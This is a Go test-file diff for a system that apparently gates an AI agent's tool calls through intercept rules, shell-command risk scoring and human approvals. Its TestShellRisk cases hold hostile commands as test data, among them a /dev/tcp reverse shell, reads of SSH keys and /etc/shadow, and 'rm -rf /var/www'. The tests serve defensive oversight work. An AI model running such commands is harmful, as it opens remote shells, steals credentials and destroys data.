@@ -16,7 +16,7 @@ func TestInterceptRulesCRUD(t *testing.T) {
 	if err := json.Unmarshal(body, &rules); err != nil || code != 200 || len(rules) != 3 {
 		t.Fatalf("seed: code=%d len=%d err=%v", code, len(rules), err)
 	}
-	if rules[0].Pattern != "Bash" || rules[0].Action != "ask" || !rules[0].Enabled {
+	if rules[0].Pattern != "high" || rules[0].Scope != "risk" || rules[0].Action != "ask" || !rules[0].Enabled {
 		t.Fatalf("first rule = %+v", rules[0])
 	}
 
@@ -141,6 +141,7 @@ func TestApprovalsDecide(t *testing.T) {
 		t.Fatal(err)
 	}
 
+	wake := a.approvals.add("a1")
 	_, body := agentsDo(t, srv, "GET", "/api/approvals?status=pending", "")
 	var list []Approval
 	if err := json.Unmarshal(body, &list); err != nil || len(list) != 1 || list[0].ID != "a1" {
@@ -163,10 +164,100 @@ func TestApprovalsDecide(t *testing.T) {
 	default:
 		t.Fatal("no hub event published")
 	}
+	select {
+	case st := <-wake:
+		if st != "approved" {
+			t.Errorf("waiter woke with %q", st)
+		}
+	default:
+		t.Fatal("the waiting tool call was not woken")
+	}
 	if code, _ = agentsDo(t, srv, "POST", "/api/approvals/a1/decide", `{"action":"deny"}`); code != 409 {
 		t.Fatalf("redecide: code=%d", code)
 	}
 	if code, _ = agentsDo(t, srv, "POST", "/api/approvals/nope/decide", `{"action":"deny"}`); code != 404 {
 		t.Fatalf("missing: code=%d", code)
+	}
+}
+
+func TestShellRisk(t *testing.T) {
+	for _, c := range []struct{ cmd, level string }{
+		{"nmap -sn 10.0.20.0/24", "low"},
+		{"cat ~/.ssh/id_rsa", "medium"},
+		{"rm -rf /var/www", "high"},
+		{"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "high"},
+		{"sudo cat /etc/shadow", "high"},
+	} {
+		if got := ShellRisk(c.cmd); got.Level != c.level {
+			t.Errorf("%q = %+v, want %s", c.cmd, got, c.level)
+		}
+	}
+}
+
+func TestEvaluateRules(t *testing.T) {
+	rules := []InterceptRule{
+		{ID: "allow", Pattern: "mcp__artex__*", Scope: "tool_name", Action: "allow", Enabled: true},
+		{ID: "deny", Pattern: "mcp__artex__dismiss_finding", Scope: "tool_name", Action: "deny", Enabled: true},
+		{ID: "risk", Pattern: "high", Scope: "risk", Action: "ask", Enabled: true},
+		{ID: "input", Pattern: "masscan", Scope: "input", Action: "deny", Enabled: true},
+		{ID: "off", Pattern: "Bash", Scope: "tool_name", Action: "deny", Enabled: false},
+	}
+	bash := func(cmd string) (toolCall, *RiskReport) {
+		in, _ := json.Marshal(map[string]string{"command": cmd})
+		r := ShellRisk(cmd)
+		return toolCall{ToolName: "Bash", ToolInput: in}, &r
+	}
+	for _, c := range []struct {
+		name   string
+		call   toolCall
+		risk   *RiskReport
+		action string
+		rule   string
+	}{
+		{"artex tool", toolCall{ToolName: "mcp__artex__graph_overview", ToolInput: json.RawMessage(`{}`)}, nil, "allow", "allow"},
+		{"deny beats allow", toolCall{ToolName: "mcp__artex__dismiss_finding", ToolInput: json.RawMessage(`{}`)}, nil, "deny", "deny"},
+	} {
+		action, rule := evaluateRules(rules, c.call, c.risk)
+		if action != c.action || rule == nil || rule.ID != c.rule {
+			t.Errorf("%s = %s %+v", c.name, action, rule)
+		}
+	}
+	call, risk := bash("nmap -sn 10.0.20.1")
+	if action, rule := evaluateRules(rules, call, risk); action != "allow" || rule != nil {
+		t.Errorf("low-risk shell = %s %+v, want allow by default (the disabled rule ignored)", action, rule)
+	}
+	call, risk = bash("rm -rf ./loot")
+	if action, rule := evaluateRules(rules, call, risk); action != "ask" || rule.ID != "risk" {
+		t.Errorf("high-risk shell = %s %+v", action, rule)
+	}
+	call, risk = bash("rm -rf x; masscan 10.0.0.0/8")
+	if action, rule := evaluateRules(rules, call, risk); action != "deny" || rule.ID != "input" {
+		t.Errorf("deny beats ask = %s %+v", action, rule)
+	}
+}
+
+func TestOldBashSeedMigrates(t *testing.T) {
+	a := New(&mockStore{}, nil, 1, 1, WithDataDir(t.TempDir()))
+	old := []InterceptRule{
+		{ID: "r1", Pattern: "Bash", Scope: "tool_name", Action: "ask", Description: "Require approval for shell commands", Enabled: true},
+		{ID: "r2", Pattern: "Bash", Scope: "tool_name", Action: "ask", Description: "mine", Enabled: true},
+	}
+	if err := a.files.WriteJSON(interceptRulesPath, old); err != nil {
+		t.Fatal(err)
+	}
+	rules, err := a.loadRules()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if rules[0].ID != "r1" || rules[0].Scope != "risk" || rules[0].Pattern != "high" || !rules[0].Enabled {
+		t.Errorf("old seed = %+v", rules[0])
+	}
+	if rules[1] != old[1] {
+		t.Errorf("an operator's own rule changed: %+v", rules[1])
+	}
+	var stored []InterceptRule
+	_ = a.files.ReadJSON(interceptRulesPath, &stored)
+	if stored[0].Scope != "risk" {
+		t.Error("the migration was not saved")
 	}
 }
